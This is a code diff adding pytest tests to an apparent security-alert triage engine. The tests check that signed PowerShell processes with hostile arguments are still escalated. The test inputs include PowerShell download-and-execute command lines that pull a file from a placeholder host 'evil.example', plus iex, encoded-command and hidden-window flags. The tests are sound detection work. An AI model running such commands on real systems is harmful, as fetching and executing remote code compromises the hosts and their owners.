@@ -279,3 +279,29 @@ class Doubted(Downplays):
 def test_a_clearance_the_critic_withdraws_gets_the_floor():
     alert = CORPUS["BTP-01-sanctioned-pentest"].alert
     assert severity_for(alert, Doubted("benign_true_positive")) == "high"
+
+
+def powershell(arguments: str) -> Alert:
+    return make_alert(process=signed("powershell.exe", f"powershell.exe {arguments}"))
+
+
+@pytest.mark.parametrize("label", CLEARING)
+@pytest.mark.parametrize(
+    "arguments",
+    [
+        "(New-Object Net.WebClient).DownloadString('http://evil.example/a')",
+        "(New-Object Net.WebClient).DownloadFile('http://evil.example/a','a.exe')",
+        "Invoke-WebRequest http://evil.example/a -OutFile a.exe",
+        "iex($payload)",
+        "-enc ????",
+        "-w hidden -File a.ps1",
+    ],
+)
+def test_a_signature_does_not_clear_a_hostile_tell(arguments, label):
+    assert verdict_for([powershell(arguments)], Clears(label)) is VerdictLabel.ESCALATE
+
+
+def test_a_signature_still_clears_a_policy_switch():
+    alert = powershell(r"-ExecutionPolicy Bypass -File C:\Scripts\a.ps1")
+    label = VerdictLabel.FALSE_POSITIVE
+    assert verdict_for([alert], Clears(label)) is label
